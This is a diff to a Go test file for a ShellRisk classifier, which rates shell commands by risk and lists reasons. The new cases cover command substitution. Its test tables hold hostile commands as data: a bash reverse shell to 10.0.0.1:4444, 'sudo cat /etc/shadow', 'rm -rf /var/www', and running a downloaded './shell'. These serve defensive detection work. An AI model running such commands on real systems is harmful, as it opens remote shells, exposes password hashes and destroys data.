@@ -188,6 +188,7 @@ func TestShellRisk(t *testing.T) {
 		{"rm -rf /var/www", "high"},
 		{"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1", "high"},
 		{"sudo cat /etc/shadow", "high"},
+		{"echo `sudo id`", "medium"},
 	} {
 		if got := ShellRisk(c.cmd); got.Level != c.level {
 			t.Errorf("%q = %+v, want %s", c.cmd, got, c.level)
@@ -643,6 +644,8 @@ func TestShellRiskRelativePath(t *testing.T) {
 		{`./exploit`, true},
 		{`chmod +x ./shell; ./shell`, true},
 		{`ls ./foo`, true},
+		{"echo $(./run)", true},
+		{"echo `./run`", true},
 		{`/usr/bin/python3 script.py`, false},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
@@ -672,6 +675,7 @@ func TestShellRiskBuildTools(t *testing.T) {
 		{`make fmt`, false},
 		{`make vet`, false},
 		{`make test; make install`, true},
+		{"x=$(make exploit)", true},
 		{`gcc --version`, true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
